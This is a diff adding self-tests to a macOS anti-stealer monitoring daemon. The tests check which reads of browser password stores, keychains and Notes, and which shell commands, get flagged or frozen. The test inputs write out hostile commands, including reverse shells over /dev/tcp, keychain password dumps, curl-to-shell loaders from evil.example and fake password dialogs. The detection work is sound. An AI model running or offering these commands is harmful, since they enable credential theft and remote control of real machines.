+                 "another security tool's root scanner reading bait is an alert; the same program without its entitlement, or not as root, is frozen")
+    precondition(exec("/usr/bin/open", ["open", "-g", "-a", "Google Chrome", "/Users/u/.aws/credentials"])?.rule == "decoy",
+                 "a program asking an app to open the bait is caught itself, not the app it asked")
     // Browser credential stores
     precondition(open("/Applications/Google Chrome.app/Contents/MacOS/Google Chrome", chrome, team: "EQHXZ8M8AV") == nil)
     precondition(open("/usr/bin/sqlite3", chrome, platform: true)?.rule == "browser-credentials")
@@ -2580,6 +2922,9 @@ func selftest() -> Never {
                  && open("/usr/libexec/sftp-server", chrome, platform: true)?.freeze == true && open("/usr/sbin/httpd", chrome, platform: true)?.freeze == true
                  && open("/System/Applications/Utilities/Script Editor.app/Contents/MacOS/Script Editor", chrome, platform: true)?.freeze == true,
                  "only launchd's own services from the sealed system may read a store")
+    let archiveUtility = "/System/Library/CoreServices/Applications/Archive Utility.app/Contents/MacOS/Archive Utility"
+    precondition(open(archiveUtility, chrome, platform: true)?.freeze == true && open(archiveUtility, "/Users/u/.aws/credentials", platform: true)?.freeze == true,
+                 "Archive Utility, which `open -a` starts through launchd, packing a browser's profile or a decoy")
     // Through a snapshot, a backup or the data volume's own path, it's the same file.
     precondition(open("/bin/cp", "/private/tmp/snap/Users/u/Library/Application Support/Google/Chrome/Default/Login Data", platform: true)?.rule == "browser-credentials"
                  && open("/tmp/evil", "/System/Volumes/Data/Users/u/.aws/credentials")?.rule == "decoy", "a snapshot's copy is your file too")
@@ -2594,9 +2939,31 @@ func selftest() -> Never {
     let arc = "/Users/u/Library/Application Support/Arc/User Data/Default/Cookies", notes = "/Users/u/Library/Group Containers/group.com.apple.notes/NoteStore.sqlite"
     precondition(open("/Applications/Arc.app/Contents/MacOS/Arc", arc, team: "S6N382Y83G") == nil && open("/usr/bin/python3", arc, platform: true)?.freeze == true
                  && open("/tmp/Arc.app/Contents/MacOS/Arc", arc)?.freeze == true, "Arc's own, signed")
+    let waterfox = "/Users/u/Library/Application Support/Waterfox/Profiles/a.default/logins.json"
+    precondition(open("/tmp/Diagnostics.app/Contents/MacOS/x", chrome, team: "ABCDE12345")?.rule == "browser-credentials"
+                 && open("/Users/u/Arcade.app/Contents/MacOS/x", "/Users/u/Library/Application Support/Firefox/Profiles/a/logins.json", team: "ABCDE12345") != nil
+                 && open("/tmp/Arc Helper.app/Contents/MacOS/x", arc, team: "ABCDE12345")?.rule == "browser-credentials"
+                 && open("/Applications/Dia.app/Contents/MacOS/Dia", chrome, team: "S6N382Y83G") == nil
+                 && open("/Applications/Waterfox.app/Contents/MacOS/waterfox", chrome, team: "ABCDE12345")?.rule == "browser-credentials",
+                 "a browser by its own name, not one that starts the same; one known only by its bundle reads its own store, never another's")
+    precondition(open("/bin/cat", waterfox, platform: true)?.rule == "browser-credentials" && open("/Applications/Waterfox.app/Contents/MacOS/waterfox", waterfox, team: "ABCDE12345") == nil
+                 && open("/bin/cat", "/Users/u/Library/Application Support/Yandex/YandexBrowser/Default/Ya Passman Data", platform: true)?.rule == "browser-credentials"
+                 && open("/Applications/Yandex.app/Contents/MacOS/Yandex", "/Users/u/Library/Application Support/Yandex/YandexBrowser/Default/Ya Passman Data", team: "ABCDE12345") == nil,
+                 "Waterfox's and Yandex's saved passwords: the browser's own, signed")
     precondition(open("/System/Applications/Notes.app/Contents/MacOS/Notes", notes, platform: true) == nil && open("/Applications/Obsidian.app/Contents/MacOS/Obsidian", notes, team: "6JSW4SJWN9") == nil
                  && open("/bin/cp", notes, platform: true)?.rule == "notes-grab" && open("/opt/homebrew/bin/node", notes, team: "HX7739G8FX")?.rule == "notes-grab",
                  "your notes: Notes, or an app you installed, never a script")
+    let notesGuarded = Engine(cfg: Config(["deadfalld", "--home", "/Users/u",
+        "--guard", #"{"label":"Apple Notes","root":"/Users/u/Library/Group Containers/group.com.apple.notes/","apps":[],"anySigned":false}"#]))
+    func nopen(_ exe: String, team: String = "", platform: Bool = false) -> String? {
+        noted(notesGuarded.evaluate(["process": ["audit_token": ["pid": 4242], "executable": ["path": exe], "team_id": team, "is_platform_binary": platform, "ppid": 1],
+                                     "event": ["open": ["fflag": 1, "file": ["path": notes]]]])?.1)?.rule
+    }
+    lastAppleScript = Date()
+    let notesItself = nopen("/System/Applications/Notes.app/Contents/MacOS/Notes", platform: true)
+    lastAppleScript = .distantPast
+    precondition(nopen("/Applications/Obsidian.app/Contents/MacOS/Obsidian", team: "6JSW4SJWN9") == "guarded-file" && notesItself == nil,
+                 "with the Notes guard on, only Apple's own may read the notes database, not any signed app; Notes itself still may, even after a script")
     precondition(open("/usr/bin/sqlite3", "/Users/u/Library/Application Support/Google/Chrome/Default/History", platform: true) == nil)
     precondition(open("/bin/dd", chrome, platform: true)?.rule == "browser-credentials" && open("/usr/bin/head", chrome, platform: true)?.rule == "browser-credentials"
                  && open("/usr/bin/sometool", chrome, platform: true)?.freeze == true, "Apple's command-line tools copy a password database as well as cp does")
@@ -2606,6 +2973,18 @@ func selftest() -> Never {
     precondition(open("/Applications/Safari.app/Contents/MacOS/Safari", safariCookies, platform: true) == nil
                  && open("/System/Library/Frameworks/WebKit.framework/Versions/A/XPCServices/com.apple.WebKit.Networking.xpc/Contents/MacOS/com.apple.WebKit.Networking",
                          safariCookies, platform: true) == nil, "Safari and WebKit read Safari's cookies")
+    func safariOpen(_ exe: String, signing: String, ppid: Int = 1) -> Verdict? {
+        noted(e.evaluate(["process": ["audit_token": ["pid": 4242], "executable": ["path": exe], "is_platform_binary": true, "signing_id": signing, "ppid": ppid],
+                          "event": ["open": ["fflag": 1, "file": ["path": safariCookies]]]])?.1)
+    }
+    let cryptexApp = Engine.cryptex + "/Applications/Safari.app/Contents/MacOS/"
+    lastAppleScript = Date()        // so Safari isn't let through as one of Apple's services: only as the cookies' own browser
+    let cryptexSafari = safariOpen(cryptexApp + "Safari", signing: "com.apple.Safari")
+    lastAppleScript = .distantPast
+    precondition(cryptexSafari == nil
+                 && safariOpen(cryptexApp + "SafariForWebKitDevelopment", signing: "com.apple.SafariForWebKitDevelopment", ppid: 4000)?.rule == "browser-credentials"
+                 && safariOpen("/tmp/Safari.app/Contents/MacOS/Safari", signing: "com.apple.Safari", ppid: 4000)?.rule == "browser-credentials",
+                 "Safari from the Cryptex macOS runs it from reads its own cookies; the program beside it that loads outside code, or a copy elsewhere, doesn't")
     precondition(open("/Applications/Microsoft Edge.app/Contents/MacOS/Microsoft Edge", chrome, team: "UBF8T346G9") == nil
                  && open("/Applications/Visual Studio Code.app/Contents/Frameworks/Code Helper.app/Contents/MacOS/Code Helper", chrome,
                          team: "UBF8T346G9")?.rule == "browser-credentials",
@@ -2689,16 +3068,80 @@ func selftest() -> Never {
     let driven = gopen(finder, wallet, platform: true)?.rule
     lastAppleScript = .distantPast
     precondition(driven == "guarded-file" && gopen(finder, wallet, platform: true) == nil, "Finder may, unless osascript ran in the last ten minutes and may be driving it")
+    let osa = Proc(pid: 9, exe: "/usr/bin/osascript", platform: true)
+    precondition(!Engine.taints(osa, args: Engine.drillPrompt, byDrill: true)
+                 && Engine.taints(osa, args: ["/usr/bin/osascript", "grab.scpt"], byDrill: true)
+                 && Engine.taints(osa, args: Engine.drillPrompt, byDrill: false),
+                 "only the drill's own no-op prompt, run by the drill, leaves Apple's apps trusted; any other script it's made to run counts")
+    // After osascript, only Apple's apps it can drive are suspect: by a scripting dictionary, or by taking documents, since
+    // every app answers the open-documents event. WiFiAgent and LinkedNotesUIService have neither; they read your keychain
+    // and notes for themselves.
+    let wifi = "/System/Library/CoreServices/WiFiAgent.app", linked = "/System/Library/Frameworks/PaperKit.framework/Contents/LinkedNotesUIService.app"
+    func mainExe(_ app: String) -> String { app + "/Contents/MacOS/" + ((app as NSString).lastPathComponent as NSString).deletingPathExtension }
+    precondition([wifi, linked].allSatisfy { !FileManager.default.fileExists(atPath: $0) || !e.drivable(mainExe($0)) }, "read from the apps' own Info.plists")
+    drivableBundles = [:]
+    var scripted = g
+    let plists: [String: [String: Any]] = [wifi: ["LSUIElement": true], linked: ["LSUIElement": true],
+        "/System/Applications/Passwords.app": ["NSAppleScriptEnabled": "No", "CFBundleURLTypes": [["CFBundleURLSchemes": ["otpauth"]]]],
+        "/System/Applications/Mail.app": ["NSAppleScriptEnabled": "Yes"], "/System/Applications/Contacts.app": ["OSAScriptingDefinition": "Contacts.sdef"],
+        "/System/Library/CoreServices/Applications/Archive Utility.app": ["CFBundleDocumentTypes": [["CFBundleTypeName": "ZIP archive"]]]]
+    scripted.bundleInfo = { plists[$0] }
+    func afterScript(_ app: String, _ path: String = "/Users/u/Library/Keychains/login.keychain-db") -> String? {
+        lastAppleScript = Date(); defer { lastAppleScript = .distantPast }
+        return noted(scripted.evaluate(["process": ["audit_token": ["pid": 4242], "executable": ["path": mainExe(app)], "is_platform_binary": true, "ppid": 1],
+                                        "event": ["open": ["fflag": 1, "file": ["path": path]]]])?.1)?.rule
+    }
+    precondition(afterScript(wifi) == nil && afterScript(linked, notes) == nil && afterScript("/System/Applications/Passwords.app") == nil
+                 && afterScript("/System/Library/CoreServices/Finder.app") == "guarded-file" && afterScript("/System/Applications/Mail.app") == "guarded-file"
+                 && afterScript("/System/Applications/Contacts.app") == "guarded-file"
+                 && afterScript("/System/Library/CoreServices/Applications/Archive Utility.app") == "guarded-file"
+                 && afterScript("/System/Applications/Gone.app") == "guarded-file",
+                 "after osascript, Apple's apps it can drive are suspect: by dictionary, by documents, or by an Info.plist it can't read")
+    drivableBundles = [:]
+    precondition(isOwnApp("/Applications/Deadfall.app/Contents/MacOS/Deadfall", app: "/Applications/Deadfall.app", locked: { _ in true })
+                 && !isOwnApp("/Applications/Deadfall.app/Contents/MacOS/Deadfall", app: "/Applications/Deadfall.app", locked: { $0 != "/Applications/Deadfall.app/Contents" })
+                 && !isOwnApp("/Users/u/Apps/Deadfall.app/Contents/MacOS/Deadfall", app: "/Users/u/Apps/Deadfall.app", locked: { _ in true })
+                 && !isOwnApp("/Applications/Deadfall.app/Contents/Resources/deadfall-drill", app: "/Applications/Deadfall.app", locked: { _ in true }),
+                 "Deadfall's own app is never frozen, only as root keeps it in Applications; the drill beside it can be")
     precondition(g.evaluate(["process": ["audit_token": ["pid": 4242], "executable": ["path": "/tmp/stealer"]],
                              "event": rename("/Users/u/Library/Application Support/Exodus", to: "/tmp/e")])?.1.rule == "guarded-file", "a guarded folder moved away")
     precondition(gopen("/Users/u/Library/Application Support/Exodus2/x", "/Users/u/Library/Application Support/Exodus2/x") == nil, "a sibling folder isn't guarded")
     let keychain = "/Users/u/Library/Keychains/login.keychain-db"
     precondition(gopen("/Applications/Slack.app/Contents/MacOS/Slack", keychain, team: "BQR82RBBHL") == nil, "signed apps may use the keychain")
     precondition(gopen("/usr/bin/sqlite3", keychain, platform: true)?.rule == "guarded-file")
+    func kopen(_ exe: String, _ signing: String) -> String? {
+        noted(g.evaluate(["process": ["audit_token": ["pid": 4242], "executable": ["path": exe], "is_platform_binary": true, "signing_id": signing, "ppid": 4100],
+                          "event": ["open": ["fflag": 1, "file": ["path": keychain]]]])?.1)?.rule
+    }
+    precondition(kopen("/usr/bin/codesign", "com.apple.security.codesign") == nil && kopen("/usr/bin/ssh", "com.apple.ssh") == nil
+                 && kopen("/tmp/ssh", "com.apple.ssh") == "guarded-file" && kopen("/usr/bin/pkgbuild", "com.apple.pkgbuild") == "guarded-file",
+                 "Apple's codesign and ssh use your keychain; a copy of ssh elsewhere, or pkgbuild packing it into an installer, may not")
     precondition(gopen("/usr/local/bin/node", keychain, team: "HX7739G8FX")?.rule == "guarded-file"
                  && gopen("/Library/Frameworks/Python.framework/Versions/3.13/bin/python3.13", keychain, team: "DJ3H93M7VJ")?.rule == "guarded-file",
                  "a signed interpreter runs any script: its signature doesn't vouch for it")
     precondition(gopen("/Users/u/Downloads/x", keychain)?.freeze == true)
+    // Apple's security tool reading the keychain: the command its exec recorded decides, never the program's name.
+    func sec(_ line: String, exe: String = "/usr/bin/security", platform: Bool = true, reused: Bool = false) -> Verdict? {
+        func me(_ start: String) -> [String: Any] {
+            ["audit_token": ["pid": 4300], "executable": ["path": exe], "is_platform_binary": platform, "signing_id": "com.apple.security", "start_time": start]
+        }
+        lineage.note(["process": me("2026-12-17T04:34:09.000000Z"), "event": ["exec": ["target": me("2026-12-17T04:34:09.000000Z"),
+                                                                                         "args": ["security"] + line.split(separator: " ").map(String.init)]]])
+        return noted(g.evaluate(["process": me(reused ? "2026-12-17T04:35:00.000000Z" : "2026-12-17T04:34:09.000000Z"),
+                                 "event": ["open": ["fflag": 1, "file": ["path": keychain]]]])?.1)
+    }
+    precondition(["find-identity -v -p codesigning", "-q find-certificate -a -p -c Apple", "list-keychains -d user", "default-keychain", "-v show-keychain-info"]
+                    .allSatisfy { sec($0) == nil } && sec("find-identity -v", exe: "/tmp/update") == nil,
+                 "security may list certificates, identities and keychains, as a build does to pick its signing key, under any name")
+    precondition(["find-generic-password -w -s x", "find-generic-password -ga me", "find-generic-password -s x", "find-internet-password -w -s x",
+                  "find-internet-password -gs x", "dump-keychain", "export -t identities -f pkcs12 -o /tmp/k.p12", "unlock-keychain -p pw",
+                  "-i find-identity", "-p x find-identity", "-qi find-identity", "list-keychains -s /tmp/k.keychain", "default-keychain -d user -s /tmp/k.keychain",
+                  "-- find-identity", ""].allSatisfy { sec($0)?.rule == "guarded-file" },
+                 "never a command that prints a password, exports a key or unlocks the keychain, -i's commands from its input, or a change to where passwords are kept")
+    precondition(sec("find-identity", exe: "/tmp/security", platform: false)?.rule == "guarded-file" && sec("find-identity", reused: true)?.rule == "guarded-file",
+                 "only Apple's own security, and only the process whose exec said so, not a later one given its pid")
+    precondition(sec("find-identity -v " + String(repeating: "x", count: 5000))?.rule == "guarded-file" && lineage.security[4300] == nil,
+                 "a run with over 4 KB of arguments isn't kept, so a flood of them can't fill the helper's memory")
     precondition(gopen("/Applications/Backup.app/Contents/MacOS/backupd", "/Users/u/.aws/credentials", team: "BACKUP1234") == nil, "a trusted backup app may read decoys")
     precondition(gopen("/Applications/Backup.app/Contents/MacOS/backupd", "/Users/u/.aws/credentials", team: "OTHER12345")?.rule == "decoy", "trust is pinned to the signer")
     precondition(gopen("/Applications/Backup.app/Contents/MacOS/backupd", keychain, team: "BACKUP1234") == nil)
@@ -2747,6 +3190,9 @@ func selftest() -> Never {
     precondition(#"{"file":{"path":"\/Users\/u\/Library\/Keychains\/login.keychain-db"}}"#.withCString { interesting($0, strlen($0), gpats) })
     // Exec behaviors
     precondition(exec("/usr/bin/osascript", ["osascript", "-e", "display dialog \"Update\" default answer \"\" with hidden answer"])?.rule == "fake-password-prompt")
+    precondition(exec("/usr/bin/osascript", ["osascript", "-e", "display dialog \"Your password expires in 3 days\" buttons {\"OK\"}"]) == nil
+                 && exec("/usr/bin/osascript", ["osascript", "-e", "display dialog \"Password:\" default answer \"\""])?.rule == "fake-password-prompt",
+                 "a notice that your password expires has nowhere to type one; a dialog with a field asking for it does")
     precondition(exec("/usr/bin/dscl", ["dscl", ".", "authonly", "u", "pw"])?.freeze == true)
     precondition(exec("/usr/bin/security", ["security", "find-generic-password", "-wa", "Chrome Safe Storage"])?.rule == "browser-key")
     precondition(exec("/usr/bin/curl", ["curl", "-F", "file=@/tmp/out.zip", "http://x"])?.rule == "archive-upload")
@@ -2759,9 +3205,31 @@ func selftest() -> Never {
                  && exec("/private/tmp/build-1/conftest", ["conftest"], platform: false)?.rule == "unsigned-temp"
                  && exec("/private/tmp/build-1/sub/conftest2", ["conftest2"], platform: false)?.rule != "unsigned-temp",
                  "one shared-folder alert per folder in ten minutes, not one per test program a build runs")
+    let sld = exec("/Users/Shared/.sld", ["/Users/Shared/.sld"], platform: false)
+    precondition(sld?.rule == "hidden-home-binary" && sld?.freeze == true
+                 && exec("/private/tmp/.tmpAbC12/test_bin", ["test_bin"], platform: false).map { $0.rule == "unsigned-temp" && !$0.freeze } == true
+                 && exec("/private/var/tmp/installer", ["installer"], platform: false)?.rule == "unsigned-temp"
+                 && exec("/private/var/tmp/installer", ["installer"], platform: false) == nil
+                 && exec("/private/var/folders/ab/x/T/703517604263", ["703517604263"], platform: false)?.rule == "unsigned-temp"
+                 && exec("/private/var/folders/ab/x/T/go-build1/b001/exe/main", ["main"], platform: false) == nil,
+                 "KandyKorn's hidden /Users/Shared/.sld, NimDoor's /var/tmp and RustBucket's $TMPDIR loaders, once each; not Rust's .tmp test folder nor go run")
+    precondition(exec("/usr/bin/python3", ["python3", "/Users/Shared/sh.py"])?.rule == "unsigned-temp" && exec("/usr/bin/python3", ["python3", "/Users/Shared/sh.py"]) == nil
+                 && exec("/usr/bin/python3", ["python3", "/Users/u/.npl"])?.freeze == true && exec("/usr/bin/python3", ["python3", "/Users/u/proj/x.py"]) == nil
+                 && exec("/usr/bin/python3", ["python3", "-m", "http.server"]) == nil && exec("/bin/bash", ["bash", "--rcfile", "/Users/u/.bashrc_work", "-i"]) == nil
+                 && exec("/bin/sh", ["/bin/sh", "/private/tmp/PKInstallSandbox.a1B2c3/Scripts/com.x.pkg.Q8z/postinstall"]) == nil,
+                 "JokerSpy's python3 /Users/Shared/sh.py, once; InvisibleFerret's python3 ~/.npl; not your scripts, python3 -m, bash --rcfile, or a package's install scripts")
     precondition(exec("/tmp/tool", ["/tmp/tool"], team: "ABCDE12345", platform: false) == nil)
     precondition(exec("/tmp/x", ["x", "-o", "stratum+tcp://pool.example:3333", "-u", "wallet"], platform: false)?.rule == "crypto-miner")
     precondition(exec("/Users/u/.cache/xmrig", ["xmrig"], platform: false)?.freeze == true)
+    let payTo = "4A" + String(repeating: "x", count: 93)
+    precondition(exec("/usr/bin/git", ["git", "commit", "-m", "Bump RandomX; pool is stratum+tcp://x:3333, -a rx/0, pay " + payTo]) == nil
+                 && exec("/opt/homebrew/bin/rg", ["rg", "--", "randomx", "."], platform: false) == nil
+                 && exec("/opt/homebrew/bin/cmake", ["cmake", "-DWITH_RANDOMX=ON", ".."], platform: false) == nil
+                 && exec("/tmp/x", ["x", "-u", payTo + ".w1"], platform: false)?.rule == "crypto-miner"
+                 && exec("/tmp/x", ["x", "-ostratum+tcp://p:3333"], platform: false)?.rule == "crypto-miner"
+                 && exec("/tmp/x", ["x", "-arx/0"], platform: false)?.rule == "crypto-miner"
+                 && exec("/tmp/x", ["x", "--algo=RX/0"], platform: false)?.rule == "crypto-miner",
+                 "a miner's settings as its own arguments, however they're written; not the same words in a commit message or a search")
     precondition(exec("/usr/bin/swift", ["swift", "build", "-c", "release"]) == nil)
 
     // Downloads, loaders and backups, from events shaped like eslogger's. File and process lookups are fixtures.
@@ -2814,7 +3282,10 @@ func selftest() -> Never {
                                    5100: [ps(5100, "/bin/zsh", group: 5100)], 5200: [ps(5200, "/bin/zsh", group: 5200)],
                                    5300: [ps(5300, "/usr/bin/make", group: 5250)], 900: [deadfallApp],
                                    5400: [ps(5400, "/System/Applications/Utilities/Script Editor.app/Contents/MacOS/Script Editor", group: 5400)],
-                                   5500: [ps(5500, "/Users/u/Downloads/Fix.app/Contents/MacOS/applet", group: 5500, platform: false)]]
+                                   5500: [ps(5500, "/Users/u/Downloads/Fix.app/Contents/MacOS/applet", group: 5500, platform: false)],
+                                   5700: [ps(5700, "/private/var/folders/x1/abc123/T/AppTranslocation/0A1B2C/d/Call.app/Contents/MacOS/Call", group: 5700, platform: false)],
+                                   // An Xcode Run Script phase as measured: the phase's sh leads its own group, under the build service
+                                   8000: [ps(8000, "/bin/sh", group: 8000), ps(7990, "/Applications/Xcode.app/Contents/SharedFrameworks/SwiftBuild.framework/Versions/A/PlugIns/SWBBuildService.bundle/Contents/MacOS/SWBBuildService", group: 7990, platform: false)]]
     d.ancestry = { family[$0] ?? [] }
     d.exists = { $0.hasPrefix("/Volumes/NAS/Mac.sparsebundle/") }
     let t0 = Date()
@@ -2871,6 +3342,8 @@ func selftest() -> Never {
                  && run(esExec("/Users/u/Downloads/Sketchy.app/Contents/MacOS/Sketchy", ["Sketchy"], pid: 4954, ppid: 900, group: 4242, by: "/usr/bin/sandbox-exec"))?.rule == "first-run",
                  "sandbox-exec run by anything else, or in a group it doesn't lead, is no cage")
     cageGroups = []
+    func walk(signed: Bool) -> [String] { ancestors(getpid(), signed: signed).map { "\($0.exe) \($0.platform) \($0.group)" } }
+    precondition(walk(signed: true) == walk(signed: false), "the rules' quick walk up the parents reads what the signed one does")
     // Script Editor opened by a web page with a script filled in: the script's download is paused with it
     let edited = run(esExec("/bin/sh", ["sh", "-c", "curl -fsSL https://x.example/p | osascript"], pid: 5401, ppid: 5400, platform: true, group: 5400))
     precondition(edited?.rule == "script-editor" && edited?.freeze == true && edited?.title == "A script in Script Editor is downloading something", "Script Editor running a download (\(edited?.rule ?? "nothing"): \(edited?.title ?? ""))")
@@ -2897,8 +3370,11 @@ func selftest() -> Never {
                  && shc("sh", "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y") == nil
                  && shc("bash", "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.3/install.sh | bash") == nil
                  && shc("bash", "wget -qO- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.3/install.sh | bash") == nil
-                 && shc("sh", "curl -fsSL https://bun.sh/install | bash") == nil,
-                 "official installers: Homebrew, rustup, nvm, bun")
+                 && shc("sh", "curl -fsSL https://bun.sh/install | bash") == nil
+                 && shc("sh", "curl -LsSf https://astral.sh/uv/install.sh | sh") == nil && shc("bash", "curl -fsSL https://claude.ai/install.sh | bash") == nil
+                 && shc("sh", "curl -fsSL https://get.pnpm.io/install.sh | sh -") == nil
+                 && shc("sh", "curl --proto '=https' --tlsv1.2 -sSf -L https://install.determinate.systems/nix | sh -s -- install") == nil,
+                 "official installers: Homebrew, rustup, nvm, bun, uv, Claude Code, pnpm, Determinate Nix")
     precondition(shc("sh", "curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh evil.example/x | bash")?.rule == "loader"
                  && shc("sh", "curl -fsSL https://raw.githubusercontent.com/Homebrevv/install/HEAD/install.sh | bash")?.rule == "loader"
                  && shc("bash", #"bash -c "$(curl -fsSL https://brew-sh.example/install.sh)""#)?.rule == "loader",
@@ -2918,6 +3394,12 @@ func selftest() -> Never {
     precondition(run(esExec("/usr/bin/osascript", ["osascript", "-e", #"do shell script "curl -s http://evil.example/x | sh""#], platform: true))?.freeze == true
                  && run(esExec("/usr/bin/osascript", ["osascript", "-e", #"do shell script "curl -s 'https://wttr.in/?format=3'""#], platform: true)) == nil,
                  "AppleScript fetching a script and running it, not fetching the weather")
+    precondition(shc("bash", "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1").map { $0.rule == "reverse-shell" && $0.freeze } == true
+                 && shc("sh", "0<&196;exec 196<>/dev/tcp/203.0.113.5/4444; sh <&196 >&196 2>&196")?.rule == "reverse-shell"
+                 && shc("bash", "exec 5<>/dev/tcp/203.0.113.5/4444; cat <&5 | while read l; do $l 2>&5 >&5; done")?.rule == "reverse-shell"
+                 && shc("bash", "timeout 1 bash -c '</dev/tcp/localhost/5432' && pg_isready | grep -i accepting") == nil
+                 && shc("bash", "exec 3<>/dev/tcp/localhost/80; echo -e 'GET / HTTP/1.0\\r\\n' >&3; cat <&3") == nil,
+                 "a shell whose input and output are a connection; not a port check, nor an HTTP request through one")
     let unclear = shc("bash", "wget -q https://example.com/list.txt && grep tool list.txt | sh")
     precondition(unclear?.rule == "pipe-to-shell" && unclear?.freeze == false, "a fetch and a shell that aren't plainly joined only alert")
     precondition(shc("sh", "git pull && swift build -c release | tee build.log") == nil && shc("sh", "curl -s https://api.example.com/v1 | jq .name") == nil,
@@ -2942,6 +3424,11 @@ func selftest() -> Never {
                  && ex("/bin/sh", ["sh"], group: 7003, at: 5) == nil, "a shell started seconds after a fetch isn't reading it")
     precondition(ex("/usr/bin/base64", ["base64", "-D"], group: 7004, at: 0) == nil && ex("/bin/zsh", ["zsh"], group: 7004, at: 0.1)?.rule == "loader",
                  "echo … | base64 -D | zsh")
+    precondition(run(esExec("/usr/bin/xxd", ["xxd", "-p", "-r"], pid: 8001, ppid: 8000, platform: true, group: 8000, tty: false)) == nil
+                 && run(esExec("/bin/sh", ["sh"], pid: 8002, ppid: 8000, platform: true, group: 8000, tty: false), at: 0.05)?.rule == "loader"
+                 && run(esExec("/usr/bin/curl", ["curl", "-fsSL", "https://x.example/v"], pid: 8003, ppid: 8000, platform: true, group: 8000, tty: false), at: 10) == nil
+                 && run(esExec("/bin/sh", ["sh"], pid: 8004, ppid: 8000, platform: true, group: 8000, tty: false), at: 10.05) == nil,
+                 "XCSSET's Run Script phase, echo HEX | xxd -p -r | sh, under Xcode's build service; a phase's own fetch isn't joined")
     // bash -c "$(curl -fsSL URL)": the shell gets the whole script, seconds after its parent ran curl
     let body = "#!/bin/bash\nset -e\n" + String(repeating: "echo 'Installing, please wait'\n", count: 30)
     precondition(ex("/usr/bin/curl", ["curl", "-fsSL", "https://evil.example/install.sh"], group: 5100, ppid: 5100, at: 0) == nil
@@ -2953,6 +3440,8 @@ func selftest() -> Never {
     // A file curl wrote to /tmp or ~/Library, run by the same group
     precondition(ex("/usr/bin/curl", ["curl", "-sLo", "/tmp/updater", "https://evil.example/u"], group: 7007, at: 0) == nil
                  && run(esExec("/private/tmp/updater", ["/tmp/updater"], group: 7007), at: 4)?.rule == "loader", "fetched to /tmp, then run")
+    precondition(ex("/usr/bin/curl", ["curl", "-sLo", "/tmp/late", "https://evil.example/u"], group: 7012, at: 0) == nil
+                 && run(esExec("/private/tmp/late", ["/tmp/late"], group: 7012), at: 121)?.rule != "loader", "a fetch two minutes old is let go, pruned or not")
     precondition(run(esExec("/private/tmp/updater", ["/tmp/updater"], ppid: 4500, group: 7008), at: 5)?.rule == "unsigned-temp", "run by something else, it's the old alert")
     precondition(ex("/usr/bin/curl", ["curl", "-O", "https://evil.example/helper.sh"], group: 7009, at: 0) == nil,
                  "curl -O writes beside you")       // cwd is /Users/u, not a temporary folder: nothing to join
@@ -3026,6 +3515,23 @@ func selftest() -> Never {
                  && sx("/usr/bin/osascript", ["osascript", "-e", "«event sysodlog» \"x\" given «class dtxt»:\"\", «class htxt»:true"])?.rule == "fake-password-prompt"
                  && sx("/usr/bin/osascript", ["osascript", "-e", "run script (\"disp\" & \"lay  dialog \\\"Password\\\" default answer \\\"\\\"\")"])?.rule == "fake-password-prompt",
                  "a password prompt however it's spelled, and from a renamed copy")
+    // In a script file osascript is handed: read only as a plain file of the account running it, and only a hidden answer counts
+    let osaDir = NSTemporaryDirectory() + "deadfalld-osa-\(getpid())"
+    try! FileManager.default.createDirectory(atPath: osaDir, withIntermediateDirectories: true)
+    FileManager.default.createFile(atPath: osaDir + "/tempAppleScript", contents: Data(hiddenPrompt.utf8))
+    FileManager.default.createFile(atPath: osaDir + "/mail.applescript", contents: Data("display dialog \"Your mail password was changed\"".utf8))
+    symlink(osaDir + "/tempAppleScript", osaDir + "/link")
+    mkfifo(osaDir + "/fifo", 0o600)
+    func osaFile(_ file: String, euid: uid_t = getuid()) -> Verdict? {
+        var p = Proc(pid: 9998, exe: "/usr/bin/osascript", platform: true)
+        p.euid = Int(euid)
+        return noted(d.onExec(p, ["osascript", file], cwd: osaDir))
+    }
+    let osaChecks = osaFile(osaDir + "/tempAppleScript")?.rule == "fake-password-prompt" && osaFile("tempAppleScript")?.freeze == true
+        && osaFile(osaDir + "/tempAppleScript", euid: getuid() + 1) == nil && osaFile(osaDir + "/link") == nil && osaFile(osaDir + "/fifo") == nil
+        && osaFile(osaDir + "/mail.applescript") == nil
+    try? FileManager.default.removeItem(atPath: osaDir)
+    precondition(osaChecks, "a password prompt in a script file of the account running it; not another's file, a link, a pipe, or a dialog with no hidden answer")
     precondition(sx("/usr/bin/osascript", ["osascript", "-e", "tell application \"Notes\" to get body of every note"])?.rule == "notes-grab"
                  && sx("/usr/bin/osascript", ["osascript", "-e", "tell application \"Notes\" to activate"]) == nil, "notes read out through Notes")
     precondition(sx("/usr/bin/dscl", ["dscl", "-u", "u", "-P", "hunter2", ".", "-read", "/Users/u"])?.rule == "password-check"
@@ -3034,6 +3540,16 @@ func selftest() -> Never {
                  && sx("/usr/bin/sudo", ["sudo", "-S", "true"], tty: true)?.rule != "password-check"
                  && sx("/usr/bin/sudo", ["sudo", "/usr/bin/grep", "-S", "x"])?.rule != "password-check",
                  "a password handed to dscl or piped into sudo -S; not sudo at a prompt, nor a command's own -S")
+    var managed = Engine(cfg: Config(["deadfalld", "--home", "/Users/u", "--trust", #"{"path":"/Applications/Agent.app","team":"AGENT12345"}"#]))
+    let agent = ps(4600, "/Applications/Agent.app/Contents/MacOS/agent", platform: false)
+    var agentTeam = "AGENT12345"
+    managed.ancestry = { $0 == 4600 ? [agent] : [ps($0, "/bin/sh", group: 4242), agent] }
+    managed.signedBy = { $0.hasPrefix("/Applications/Agent.app/") ? agentTeam : nil }
+    func authonly(_ ppid: Int) -> String? { noted(managed.evaluate(esExec("/usr/bin/dscl", ["dscl", "/Search", "-authonly", "u", "pw"], ppid: ppid, platform: true))?.1)?.rule }
+    let byAgent = authonly(4600), underAgent = authonly(4610)
+    agentTeam = "OTHER12345"
+    precondition(byAgent == nil && underAgent == "password-check" && authonly(4600) == "password-check",
+                 "an app you trust, by its developer, may check your password with dscl itself; not something it started, nor another signer at its path")
     precondition(sx("/usr/bin/security", ["security", "-q", "find-generic-password", "-wa", "Chrome"])?.rule == "browser-key"
                  && sx("/usr/bin/security", ["security", "find-generic-password", "-w", "-s", "Brave Safe Storage"])?.rule == "browser-key"
                  && sx("/usr/bin/security", ["security", "dump-keychain", "-d"])?.rule == "browser-key"
